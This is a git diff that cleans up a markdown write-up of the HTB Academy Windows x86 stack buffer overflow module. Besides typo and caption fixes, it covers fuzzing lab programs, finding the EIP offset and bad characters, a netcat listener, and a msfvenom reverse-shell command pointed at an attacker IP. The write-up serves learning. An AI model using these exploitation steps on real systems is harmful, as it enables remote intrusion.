@@ -118,10 +118,9 @@ This module delivers a step-by-step technical guide to Windows x86 stack overflo
 #### Technical Methodology & Exploit Execution:
 
 ```bash
-xfreerdp /v:<target-IP> /u:htb-student /p:Academy_student!
-/dynamic-resolution
+xfreerdp /v:<target-IP> /u:htb-student /p:Academy_student! /dynamic-resolution
 ```
-and will be reffered as 'RDP login to the target machine'.
+and will be referred as 'RDP login to the target machine'.
 
 
 ### Debugging Windows Programs
@@ -135,18 +134,18 @@ and will be reffered as 'RDP login to the target machine'.
 
 First, we will RDP login to the target machine:
 
-We have the debugger program x32dgb, lets open it:
+We have the debugger program x32dgb, let's open it:
 
 We go to file→ open:
 
 ![Figure 2.1 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p002_01.jpg)
-*_Figure 2.1 — Lab execution and output verification (Page 2)_*
+*Figure 2.1 — Lab execution and output verification (Page 2)*
 
 ![Figure 2.2 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p002_02.jpg)
-*_Figure 2.2 — Lab execution and output verification (Page 2)_*
+*Figure 2.2 — Lab execution and output verification (Page 2)*
 
 ![Figure 2.3 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p002_03.jpg)
-*_Figure 2.3 — Lab execution and output verification (Page 2)_*
+*Figure 2.3 — Lab execution and output verification (Page 2)*
 
 
 And select the 'Free CD to MP3 Converter', from the Desktop:
@@ -155,18 +154,18 @@ And select the 'Free CD to MP3 Converter', from the Desktop:
 
 Now we see the debugging data of the process.
 
-Lets open File → Attach:
+Let's open File → Attach:
 
 Here we can see the name of the process – 'cdextract'.
 
 ![Figure 3.1 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p003_01.jpg)
-*_Figure 3.1 — Lab execution and output verification (Page 3)_*
+*Figure 3.1 — Lab execution and output verification (Page 3)*
 
 ![Figure 3.2 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p003_02.jpg)
-*_Figure 3.2 — Lab execution and output verification (Page 3)_*
+*Figure 3.2 — Lab execution and output verification (Page 3)*
 
 ![Figure 3.3 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p003_03.jpg)
-*_Figure 3.3 — Lab execution and output verification (Page 3)_*
+*Figure 3.3 — Lab execution and output verification (Page 3)*
 
 
 ### Fuzzing Parameters
@@ -185,20 +184,20 @@ python -c "print('A'*5000, file=open('fuzz.wav', 'w'))"
 ```
 
 
-Now lets open the 'Free CD to MP3 Converter' with the debugger, and we
+Now let's open the 'Free CD to MP3 Converter' with the debugger, and we
 select 'Encode':
 
 
 And we proceed to encode the created 'fuzz' file:
 
 ![Figure 4.1 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p004_01.jpg)
-*_Figure 4.1 — Lab execution and output verification (Page 4)_*
+*Figure 4.1 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.2 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p004_02.jpg)
-*_Figure 4.2 — Lab execution and output verification (Page 4)_*
+*Figure 4.2 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.3 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p004_03.jpg)
-*_Figure 4.3 — Lab execution and output verification (Page 4)_*
+*Figure 4.3 — Lab execution and output verification (Page 4)*
 
 
 Now:
@@ -221,10 +220,10 @@ Which makes 5000 bytes the smallest value (divisible by 1000) that overruns
 the EIP register.
 
 ![Figure 5.1 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p005_01.jpg)
-*_Figure 5.1 — Lab execution and output verification (Page 5)_*
+*Figure 5.1 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.2 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p005_02.jpg)
-*_Figure 5.2 — Lab execution and output verification (Page 5)_*
+*Figure 5.2 — Lab execution and output verification (Page 5)*
 
 
 ### Controlling EIP
@@ -236,7 +235,7 @@ the EIP register.
 
 #### Technical Methodology & Exploit Execution:
 
-First, lets encode the string 'B5eB' using ASCII:
+First, let's encode the string 'B5eB' using ASCII:
 B – 0x42, 5 – 0x35, e – 0x65.
 So the ASCII encoded 'B5eB' will be 0x42356542.
 Now, We take the EIP value, and with the tool 'pattern_offset.rb' – located in
@@ -248,11 +247,14 @@ framework/tools/exploit/pattern_offset.rb -q 0x42356542
 
 
 Identifying Bad Characters:
-Question: Try to repeat what you learned in this section to identify all bad
-characters for our program. What is the total number of bad characters you
-identified? "Note: the result may differ from what was shown in this section"
-Answer: 0
-Method: First we will have to prepare the payload file – 'chars.wav', which will
+> **Lab Question**: Try to repeat what you learned in this section to identify all bad characters for our program. What is the total number of bad characters you identified? "Note: the result may differ from what was shown in this section"
+>
+> **Flag / Answer**: `0`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+First we will have to prepare the payload file – 'chars.wav', which will
 server as input to the 'CD to MP3 converter'.
 For that we will first confirm python is installed on the target machine:
 ```bash
@@ -263,10 +265,10 @@ python --version
 Now, we will use the pre-installed python IDE to run the following script:
 
 ![Figure 6.1 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p006_01.jpg)
-*_Figure 6.1 — Lab execution and output verification (Page 6)_*
+*Figure 6.1 — Lab execution and output verification (Page 6)*
 
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p006_02.png)
-*_Figure 6.2 — Lab execution and output verification (Page 6)_*
+*Figure 6.2 — Lab execution and output verification (Page 6)*
 
 
 def bad_chars():
@@ -324,10 +326,10 @@ intervals of 1000):
 And we run it, to create a file 'chars.wav' (we run the script in the desktop):
 
 ![Figure 8.1 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p008_01.jpg)
-*_Figure 8.1 — Lab execution and output verification (Page 8)_*
+*Figure 8.1 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p008_02.jpg)
-*_Figure 8.2 — Lab execution and output verification (Page 8)_*
+*Figure 8.2 — Lab execution and output verification (Page 8)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -338,17 +340,17 @@ ERC --bytearray
 It will generate us list of bytes array:
 
 ![Figure 9.1 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p009_01.jpg)
-*_Figure 9.1 — Lab execution and output verification (Page 9)_*
+*Figure 9.1 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p009_02.jpg)
-*_Figure 9.2 — Lab execution and output verification (Page 9)_*
+*Figure 9.2 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.3 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p009_03.jpg)
-*_Figure 9.3 — Lab execution and output verification (Page 9)_*
+*Figure 9.3 — Lab execution and output verification (Page 9)*
 
 
 It will create us the files 'ByteArray_1.txt' and 'ByteArray_1.bin' in the desktop,
-to be used in the characters comparasion:
+to be used in the characters comparison:
 
 
 Now, we will encode the converter with chars.wav:
@@ -360,32 +362,32 @@ will take the value of 'ESP' register (the stack pointer register):
 Its '0014F974'.
 
 ![Figure 10.1 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p010_01.jpg)
-*_Figure 10.1 — Lab execution and output verification (Page 10)_*
+*Figure 10.1 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.2 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p010_02.jpg)
-*_Figure 10.2 — Lab execution and output verification (Page 10)_*
+*Figure 10.2 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.3 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p010_03.jpg)
-*_Figure 10.3 — Lab execution and output verification (Page 10)_*
+*Figure 10.3 — Lab execution and output verification (Page 10)*
 
 
 #### Technical Methodology & Exploit Execution:
 
 ERC --compare 0014F974 C:\Users\htb-
 student\Desktop\ByteArray_1.bin
-To compare the stack with the bin file for comparasion:
+To compare the stack with the bin file for comparison:
 
 
 There are no characters missing, which makes the number of bad characters: 0.
 
 ![Figure 11.1 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p011_01.jpg)
-*_Figure 11.1 — Lab execution and output verification (Page 11)_*
+*Figure 11.1 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.2 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p011_02.jpg)
-*_Figure 11.2 — Lab execution and output verification (Page 11)_*
+*Figure 11.2 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.3 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p011_03.jpg)
-*_Figure 11.3 — Lab execution and output verification (Page 11)_*
+*Figure 11.3 — Lab execution and output verification (Page 11)*
 
 
 ### Finding a Return Instruction
@@ -407,10 +409,10 @@ We search the required string as hex '54C3'
 We run the search:
 
 ![Figure 12.1 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p012_01.jpg)
-*_Figure 12.1 — Lab execution and output verification (Page 12)_*
+*Figure 12.1 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.2 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p012_02.png)
-*_Figure 12.2 — Lab execution and output verification (Page 12)_*
+*Figure 12.2 — Lab execution and output verification (Page 12)*
 
 
 ### Jumping to Shellcode
@@ -432,15 +434,14 @@ nc -lnvp 4444
 Now, we will use msfvenom to generate windows reverse shell payload, as
 ```bash
 python syntax:
-msfvenom -p 'windows/shell_reverse_tcp' LHOST=`<attacker-IP>`
+msfvenom -p 'windows/shell_reverse_tcp' LHOST=<attacker-IP> LPORT=4444 -f 'python'
 ```
-LPORT=4444 -f 'python'
 
 ![Figure 13.1 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p013_01.jpg)
-*_Figure 13.1 — Lab execution and output verification (Page 13)_*
+*Figure 13.1 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.2 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p013_02.jpg)
-*_Figure 13.2 — Lab execution and output verification (Page 13)_*
+*Figure 13.2 — Lab execution and output verification (Page 13)*
 
 
 We get the payload:
@@ -473,10 +474,10 @@ exploit()
 ```
 
 ![Figure 14.1 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p014_01.jpg)
-*_Figure 14.1 — Lab execution and output verification (Page 14)_*
+*Figure 14.1 — Lab execution and output verification (Page 14)*
 
 ![Figure 14.2 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p014_02.jpg)
-*_Figure 14.2 — Lab execution and output verification (Page 14)_*
+*Figure 14.2 — Lab execution and output verification (Page 14)*
 
 
 *
@@ -485,17 +486,17 @@ exploit()
 The script will generate a file 'exploit.wav':
 
 
-Now lets open from the documents the admin privileged 'Free CD to MP3' (not
+Now let's open from the documents the admin privileged 'Free CD to MP3' (not
 using the debugger), and encode the exploit.wav:
 
 ![Figure 15.1 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p015_01.jpg)
-*_Figure 15.1 — Lab execution and output verification (Page 15)_*
+*Figure 15.1 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.2 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p015_02.jpg)
-*_Figure 15.2 — Lab execution and output verification (Page 15)_*
+*Figure 15.2 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.3 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p015_03.jpg)
-*_Figure 15.3 — Lab execution and output verification (Page 15)_*
+*Figure 15.3 — Lab execution and output verification (Page 15)*
 
 
 Upon encoding – we get a shell:
@@ -504,13 +505,13 @@ Upon encoding – we get a shell:
 From here the path to obtain the flag is short:
 
 ![Figure 16.1 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p016_01.jpg)
-*_Figure 16.1 — Lab execution and output verification (Page 16)_*
+*Figure 16.1 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.2 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p016_02.jpg)
-*_Figure 16.2 — Lab execution and output verification (Page 16)_*
+*Figure 16.2 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.3 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p016_03.jpg)
-*_Figure 16.3 — Lab execution and output verification (Page 16)_*
+*Figure 16.3 — Lab execution and output verification (Page 16)*
 
 
 ### Remote Fuzzing
@@ -522,18 +523,18 @@ From here the path to obtain the flag is short:
 
 #### Technical Methodology & Exploit Execution:
 
-First lets connect to the target machine:
+First let's connect to the target machine:
 
-We have the program 'CloudMe' running in it. Lets open it:
+We have the program 'CloudMe' running in it. Let's open it:
 
 
-Now lets go to the x32dgb attach:
+Now let's go to the x32dgb attach:
 
 ![Figure 17.1 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p017_01.jpg)
-*_Figure 17.1 — Lab execution and output verification (Page 17)_*
+*Figure 17.1 — Lab execution and output verification (Page 17)*
 
 ![Figure 17.2 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p017_02.jpg)
-*_Figure 17.2 — Lab execution and output verification (Page 17)_*
+*Figure 17.2 — Lab execution and output verification (Page 17)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -549,13 +550,13 @@ Now that we know the target IP , and port – we will proceed to fuzz the
 program using the following python script:
 
 ![Figure 18.1 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p018_01.jpg)
-*_Figure 18.1 — Lab execution and output verification (Page 18)_*
+*Figure 18.1 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.2 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p018_02.jpg)
-*_Figure 18.2 — Lab execution and output verification (Page 18)_*
+*Figure 18.2 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.3 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p018_03.jpg)
-*_Figure 18.3 — Lab execution and output verification (Page 18)_*
+*Figure 18.3 — Lab execution and output verification (Page 18)*
 
 
 import socket
@@ -585,7 +586,7 @@ Before we run it, we will attach the CloudMe Process on x32dbg:
 →
 
 ![Figure 19.1 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p019_01.jpg)
-*_Figure 19.1 — Lab execution and output verification (Page 19)_*
+*Figure 19.1 — Lab execution and output verification (Page 19)*
 
 
 Once attached, we will run the 'fuzzing.py':
@@ -594,18 +595,18 @@ The line 'breakpoint()' in the script, stops the iteration until a user input is
 received in the form of 'c' – to proceed to the next iteration:
 
 Up until 1000 bytes fuzzing payload the assembly instructions, and the EIP
-registeer remain the same.
+register remain the same.
 
 But on the 1500 bytes payload:
 
 ![Figure 20.1 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p020_01.jpg)
-*_Figure 20.1 — Lab execution and output verification (Page 20)_*
+*Figure 20.1 — Lab execution and output verification (Page 20)*
 
 ![Figure 20.2 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p020_02.jpg)
-*_Figure 20.2 — Lab execution and output verification (Page 20)_*
+*Figure 20.2 — Lab execution and output verification (Page 20)*
 
 ![Figure 20.3 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p020_03.jpg)
-*_Figure 20.3 — Lab execution and output verification (Page 20)_*
+*Figure 20.3 — Lab execution and output verification (Page 20)*
 
 
 ### Remote Exploitation
@@ -617,7 +618,7 @@ But on the 1500 bytes payload:
 
 #### Technical Methodology & Exploit Execution:
 
-First, lets ready a netcat listener, listeneing on the arbitrary port of
+First, let's ready a netcat listener, listening on the arbitrary port of
 4444:
 ```bash
 nc -lnvp 4444
@@ -627,15 +628,14 @@ nc -lnvp 4444
 Now, we will use msfvenom to generate windows reverse shell payload, as
 ```bash
 python syntax:
-msfvenom -p 'windows/shell_reverse_tcp' LHOST=`<attacker-IP>`
+msfvenom -p 'windows/shell_reverse_tcp' LHOST=<attacker-IP> LPORT=4444 -f 'python'
 ```
-LPORT=4444 -f 'python'
 
 ![Figure 21.1 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p021_01.jpg)
-*_Figure 21.1 — Lab execution and output verification (Page 21)_*
+*Figure 21.1 — Lab execution and output verification (Page 21)*
 
 ![Figure 21.2 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p021_02.jpg)
-*_Figure 21.2 — Lab execution and output verification (Page 21)_*
+*Figure 21.2 — Lab execution and output verification (Page 21)*
 
 
 *
@@ -658,23 +658,23 @@ suggests – the payload is for the listener in 10.10.15.10:1234, not our listen
 10.10.15.74:4444. *
 
 ![Figure 22.1 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p022_01.jpg)
-*_Figure 22.1 — Lab execution and output verification (Page 22)_*
+*Figure 22.1 — Lab execution and output verification (Page 22)*
 
 ![Figure 22.2 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p022_02.jpg)
-*_Figure 22.2 — Lab execution and output verification (Page 22)_*
+*Figure 22.2 — Lab execution and output verification (Page 22)*
 
 ![Figure 22.3 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p022_03.png)
-*_Figure 22.3 — Lab execution and output verification (Page 22)_*
+*Figure 22.3 — Lab execution and output verification (Page 22)*
 
 ![Figure 22.4 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p022_04.jpg)
-*_Figure 22.4 — Lab execution and output verification (Page 22)_*
+*Figure 22.4 — Lab execution and output verification (Page 22)*
 
 
 *
 *
 
 
-Now lets run the script:
+Now let's run the script:
 ```bash
 python win32bof_exploit_remote_py.py
 ```
@@ -686,13 +686,13 @@ reverse shell:
 Now all we have to do is to take the flag from the user's desktop:
 
 ![Figure 23.1 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p023_01.jpg)
-*_Figure 23.1 — Lab execution and output verification (Page 23)_*
+*Figure 23.1 — Lab execution and output verification (Page 23)*
 
 ![Figure 23.2 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p023_02.jpg)
-*_Figure 23.2 — Lab execution and output verification (Page 23)_*
+*Figure 23.2 — Lab execution and output verification (Page 23)*
 
 ![Figure 23.3 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p023_03.jpg)
-*_Figure 23.3 — Lab execution and output verification (Page 23)_*
+*Figure 23.3 — Lab execution and output verification (Page 23)*
 
 
 ### Capstone: Skills Assessment
@@ -713,35 +713,35 @@ Main machine:
 Side machine:
 
 ![Figure 24.1 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p024_01.png)
-*_Figure 24.1 — Lab execution and output verification (Page 24)_*
+*Figure 24.1 — Lab execution and output verification (Page 24)*
 
 ![Figure 24.2 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p024_02.png)
-*_Figure 24.2 — Lab execution and output verification (Page 24)_*
+*Figure 24.2 — Lab execution and output verification (Page 24)*
 
 
-Lets RDP to the side machine, and get in there the 'assessment.zip':
+Let's RDP to the side machine, and get in there the 'assessment.zip':
 
 
 After unzipping, we get the following files:
 
 
-There is a file 'win32bof.exe'. lets open it with the debugger:
+There is a file 'win32bof.exe'. let's open it with the debugger:
 
 
 Now, the target machine is listening on the port '21449' for remote
 connections (as we are told by the skill assessments instructions).
 
 ![Figure 25.1 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p025_01.jpg)
-*_Figure 25.1 — Lab execution and output verification (Page 25)_*
+*Figure 25.1 — Lab execution and output verification (Page 25)*
 
 ![Figure 25.2 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p025_02.jpg)
-*_Figure 25.2 — Lab execution and output verification (Page 25)_*
+*Figure 25.2 — Lab execution and output verification (Page 25)*
 
 ![Figure 25.3 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p025_03.jpg)
-*_Figure 25.3 — Lab execution and output verification (Page 25)_*
+*Figure 25.3 — Lab execution and output verification (Page 25)*
 
 
-So lets prepare the python fuzzing script:
+So let's prepare the python fuzzing script:
 import socket
 from struct import pack
 
@@ -769,10 +769,10 @@ we will save it as fuzz.py:
 target machine, all operations are currently performed on the side machine. *
 
 ![Figure 26.1 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p026_01.jpg)
-*_Figure 26.1 — Lab execution and output verification (Page 26)_*
+*Figure 26.1 — Lab execution and output verification (Page 26)*
 
 
-The script will fuzz 50 bytes at every iteration. Lets run the script:
+The script will fuzz 50 bytes at every iteration. Let's run the script:
 
 The program will crash after 500 bytes:
 
@@ -794,10 +794,10 @@ IP = "127.0.0.1"
 port = 21449
 
 ![Figure 27.1 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p027_01.jpg)
-*_Figure 27.1 — Lab execution and output verification (Page 27)_*
+*Figure 27.1 — Lab execution and output verification (Page 27)*
 
 ![Figure 27.2 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p027_02.jpg)
-*_Figure 27.2 — Lab execution and output verification (Page 27)_*
+*Figure 27.2 — Lab execution and output verification (Page 27)*
 
 
 def offset():
@@ -815,7 +815,7 @@ above.
 Upon script execution:
 
 ![Figure 28.1 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p028_01.jpg)
-*_Figure 28.1 — Lab execution and output verification (Page 28)_*
+*Figure 28.1 — Lab execution and output verification (Page 28)*
 
 
 We can observe that the EIP register value was modified to 70413670.
@@ -839,10 +839,10 @@ As we did in 'Identifying Bad Characters' section.
 And we will now run the following script as bad_chars.py:
 
 ![Figure 29.1 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p029_01.jpg)
-*_Figure 29.1 — Lab execution and output verification (Page 29)_*
+*Figure 29.1 — Lab execution and output verification (Page 29)*
 
 ![Figure 29.2 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p029_02.jpg)
-*_Figure 29.2 — Lab execution and output verification (Page 29)_*
+*Figure 29.2 — Lab execution and output verification (Page 29)*
 
 
 import socket
@@ -905,13 +905,13 @@ And run it:
 We take the ESP (stack pointer register) value: '00EFFB48'
 
 ![Figure 31.1 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p031_01.jpg)
-*_Figure 31.1 — Lab execution and output verification (Page 31)_*
+*Figure 31.1 — Lab execution and output verification (Page 31)*
 
 ![Figure 31.2 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p031_02.jpg)
-*_Figure 31.2 — Lab execution and output verification (Page 31)_*
+*Figure 31.2 — Lab execution and output verification (Page 31)*
 
 ![Figure 31.3 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p031_03.jpg)
-*_Figure 31.3 — Lab execution and output verification (Page 31)_*
+*Figure 31.3 — Lab execution and output verification (Page 31)*
 
 
 And run the compare on logs:
@@ -921,17 +921,17 @@ student\Desktop\ByteArray_1.bin
 
 We have a bad character 0x00, but we are not done yet.
 
-Lets exploit the bad character from the check and run again:
+Let's exploit the bad character from the check and run again:
 ERC --bytearray -bytes 0x00
 
 
 And in the desktop the file 'ByteArray_2.bin' appears:
 
 ![Figure 32.1 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p032_01.jpg)
-*_Figure 32.1 — Lab execution and output verification (Page 32)_*
+*Figure 32.1 — Lab execution and output verification (Page 32)*
 
 ![Figure 32.2 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p032_02.jpg)
-*_Figure 32.2 — Lab execution and output verification (Page 32)_*
+*Figure 32.2 — Lab execution and output verification (Page 32)*
 
 
 We will also remove the byte '0x00' from the 'bad_chars.py' script:
@@ -945,16 +945,16 @@ ERC --compare 00EFFB48 C:\Users\htb-
 student\Desktop\ByteArray_2.bin
 
 ![Figure 33.1 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p033_01.jpg)
-*_Figure 33.1 — Lab execution and output verification (Page 33)_*
+*Figure 33.1 — Lab execution and output verification (Page 33)*
 
 ![Figure 33.2 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p033_02.jpg)
-*_Figure 33.2 — Lab execution and output verification (Page 33)_*
+*Figure 33.2 — Lab execution and output verification (Page 33)*
 
 ![Figure 33.3 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p033_03.jpg)
-*_Figure 33.3 — Lab execution and output verification (Page 33)_*
+*Figure 33.3 — Lab execution and output verification (Page 33)*
 
 
-Now we see the 0x0A is a bad character as well, lets create a new byte-array
+Now we see the 0x0A is a bad character as well, let's create a new byte-array
 file, without that bad character as well
 
 ERC --bytearray -bytes 0x00,0x0A
@@ -965,19 +965,19 @@ And now we give 'ByteArray_3.bin' file
 Now we also remove it from the bad_chars.py' script:
 
 ![Figure 34.1 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p034_01.jpg)
-*_Figure 34.1 — Lab execution and output verification (Page 34)_*
+*Figure 34.1 — Lab execution and output verification (Page 34)*
 
 ![Figure 34.2 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p034_02.jpg)
-*_Figure 34.2 — Lab execution and output verification (Page 34)_*
+*Figure 34.2 — Lab execution and output verification (Page 34)*
 
 ![Figure 34.3 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p034_03.jpg)
-*_Figure 34.3 — Lab execution and output verification (Page 34)_*
+*Figure 34.3 — Lab execution and output verification (Page 34)*
 
 
 And refresh debugger once again.
 Then – we run the bad_chars.py again:
 
-We note that the ESP value is not a bit difference, lets proceed:
+We note that the ESP value is not a bit difference, let's proceed:
 →
 ERC --compare 00D0FB48 C:\Users\htb-
 student\Desktop\ByteArray_3.bin
@@ -985,18 +985,18 @@ student\Desktop\ByteArray_3.bin
 
 0x0D is a bad character as well.
 
-Lets repeat the same process:
+Let's repeat the same process:
 ERC --bytearray -bytes 0x00,0x0A,0x0D
 →
 
 ![Figure 35.1 — Lab execution and output verification (Page 35)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p035_01.jpg)
-*_Figure 35.1 — Lab execution and output verification (Page 35)_*
+*Figure 35.1 — Lab execution and output verification (Page 35)*
 
 ![Figure 35.2 — Lab execution and output verification (Page 35)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p035_02.jpg)
-*_Figure 35.2 — Lab execution and output verification (Page 35)_*
+*Figure 35.2 — Lab execution and output verification (Page 35)*
 
 ![Figure 35.3 — Lab execution and output verification (Page 35)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p035_03.jpg)
-*_Figure 35.3 — Lab execution and output verification (Page 35)_*
